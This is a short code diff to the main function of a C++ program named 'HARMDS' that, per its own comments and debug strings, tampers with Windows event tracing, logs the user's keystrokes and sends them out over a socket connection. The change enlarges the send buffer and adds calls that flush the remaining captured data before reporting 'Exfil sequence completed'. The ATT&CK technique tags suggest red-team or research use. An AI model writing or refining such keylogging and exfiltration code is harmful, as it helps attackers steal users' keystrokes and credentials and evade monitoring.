@@ -104,7 +104,7 @@ int main() {
 	OutputDebugStringW(L"[KD - HARMDS] ETW has been tampered with (T1055.001, T1685)");
 
 	// Keylog Time - grabs user's keyboard input
-	BufferedSender sender(1024, 500);
+	BufferedSender sender(1024, 50000);
 	sender.StartAutoFlush(50);
 	if (!SendWinsockData("STARTING HARMDS CONNECTION!\n")) {
 		OutputDebugStringW(L"[KD - HARMDS] HARMDS connection failed");
@@ -115,6 +115,8 @@ int main() {
 
 	// Wait
 	Sleep(100000);
+	sender.StopAutoFlush();
+	sender.FlushRemaining();
 
 	SendWinsockData("Exfil sequence completed!\n");
 	OutputDebugStringW(L"[KD - HARMDS] Exfil sequence completed\n");
